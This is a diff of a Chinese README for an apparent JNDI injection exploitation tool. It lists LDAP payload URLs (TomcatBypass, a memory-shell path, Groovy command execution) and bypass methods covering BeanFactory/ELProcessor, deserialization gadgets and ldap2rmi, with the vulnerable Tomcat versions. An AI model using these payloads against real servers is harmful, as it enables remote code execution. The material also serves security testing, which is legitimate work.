@@ -6,29 +6,34 @@ JNDI injection payload 的**Gadget与Payload不区分大小写**。
 jndi:ldap://127.0.0.1:1389/TomcatBypass <-----+  /M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
 ```
 
-# Basic
+# 远程类加载
 
-引用远程类加载方式打入。
+## Basic
 
 Oracle JDK 11.0.1, 8u191, 7u201, and 6u211 及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性
 com.sun.jndi.ldap.object.trustURLCodebase 的默认值设置为 false ，即默认不允许 LDAP 从远程地址加载 objectfactory 类。
 
-# ELProcessor
+# 本地工厂类加载
 
-本地工厂类加载方式打入
+## ELProcessor
 
-依赖 org.apache.naming.factory.BeanFactory 构造EL表达式
+依赖:
+- org.apache.naming.factory.BeanFactory
+- javax.el.ELProcessor
 
 9.0.63后forceString选项已作为安全强化措施删除。
+
 tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 2.6.7）可用。
++-
+## Deserialization
 
-# Deserialization
-
-通过反序列化触发 gadget。
+向 javaSerializedData 属性中写入 gadget 的序列化数据
 
 # Groovy
 
-依赖: groovy.lang.GroovyShell
+依赖: 
+- org.apache.naming.factory.BeanFactory
+- groovy.lang.GroovyShell
 
 ```
 ldap://127.0.0.1:1389/groovy/command/calc
@@ -62,7 +67,7 @@ ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSource
 
 # ldap2rmi
 
-通过设置javaRemoteLocation来使用com.sun.jndi.ldap.Obj#decodeRmiObject还原Factory对象，从ldap转换成rmi进行绕过
+通过设置 javaRemoteLocation 来使用 `com.sun.jndi.ldap.Obj#decodeRmiObject`*//85207 还原 Factory 对象，从ldap转换成rmi进行绕过
 
 ```示例
 ldap://127.0.0.1:1389/ldap2rmi/rmi参数
